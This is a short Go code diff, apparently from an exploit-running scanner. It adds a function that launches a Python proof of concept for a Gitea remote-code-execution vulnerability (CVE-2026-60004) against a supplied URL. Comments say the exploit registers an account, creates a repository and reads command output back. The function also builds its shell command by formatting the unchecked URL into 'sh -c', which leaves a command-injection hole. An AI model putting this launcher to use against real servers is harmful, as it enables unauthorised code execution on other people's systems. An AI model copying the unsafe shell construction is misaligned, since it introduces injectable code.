@@ -63,3 +63,25 @@ fmt.Println(out_str)
 
 
 
+
+
+func gitea( url string)  {
+
+
+//using python by line cmd to trigger exploit in url (CVE-2026-60004 diffpatch RCE)
+//registers its own account, creates a repo and reads the command output in-band
+
+
+cmd := fmt.Sprintf("python3 pocs/cve_2026_60004.py %s",  url)
+
+//fmt.Println(cmd)
+
+c := exec.Command("sh" , "-c" ,  cmd)
+out , err_combined := c.CombinedOutput()
+if err_combined != nil { fmt.Println(err_combined);return}
+
+out_str := string(out)
+
+fmt.Println(out_str)
+
+}
